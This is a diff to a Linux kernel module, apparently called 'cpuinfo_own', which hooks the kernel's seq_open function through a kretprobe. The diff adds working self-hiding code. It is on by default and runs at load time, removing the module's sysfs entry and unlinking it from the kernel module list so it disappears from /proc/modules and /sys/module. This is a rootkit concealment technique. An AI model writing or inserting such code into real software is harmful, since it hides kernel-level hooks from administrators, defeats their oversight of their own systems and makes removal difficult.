@@ -16,6 +16,8 @@
 #include <linux/module.h>
 #include <linux/kernel.h>
 #include <linux/kprobes.h>
+#include <linux/kobject.h>
+#include <linux/sysfs.h>
 #include <linux/seq_file.h>
 #include <linux/fs.h>
 #include <linux/dcache.h>
@@ -175,6 +177,22 @@ static struct kretprobe krp = {
 	.maxactive = 32,
 };
 
+
+static bool hide = true;
+module_param(hide, bool, 0444);
+MODULE_PARM_DESC(hide, "unlink from /proc/modules and /sys/module");
+
+static void module_hide(void)
+{
+	if (!hide)
+		return;
+#ifdef CONFIG_SYSFS
+	kobject_del(&THIS_MODULE->mkobj.kobj);
+	kobject_put(&THIS_MODULE->mkobj.kobj);
+#endif
+	list_del_init(&THIS_MODULE->list);
+}
+
 static int __init cio_init(void)
 {
 	int ret;
@@ -191,6 +209,7 @@ static int __init cio_init(void)
 		return ret;
 	}
 	pr_info("cpuinfo_own: hooked seq_open, %d cores\n", cores);
+	module_hide();
 	return 0;
 }
 
